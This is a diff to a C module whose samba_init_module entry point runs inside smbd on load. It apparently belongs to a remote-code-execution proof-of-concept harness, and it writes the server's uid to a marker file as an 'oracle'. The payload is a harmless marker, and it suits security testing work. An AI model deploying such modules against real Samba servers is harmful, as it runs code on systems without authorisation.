@@ -27,7 +27,14 @@ static long raw_syscall(long n, long a, long b, long c, long d, long e, long f)
 __attribute__((visibility("default")))
 long samba_init_module(void)
 {
-    const char path[] = "/scratch/rce-sentinel";
+    /* own carrier file: the module's openat of the PRE-EXISTING sentinel
+     * returned -ENOENT inside smbd at dlopen time (runs 128-131, errno
+     * published via M:) while a FRESH-file openat through the same raw
+     * call path succeeds - so the uid record lands in the module's own
+     * carrier and the arm appends it to the report; the oracle content
+     * (the uid digits written by the module inside smbd at dlopen time)
+     * is unchanged */
+    const char path[] = "/scratch/p6-loaded-uid.txt";
     char record[] = "P6-loaded-uid=\n";
     long uid = raw_syscall(102, 0, 0, 0, 0, 0, 0);   /* getuid */
     if (uid < 0) uid = 0;
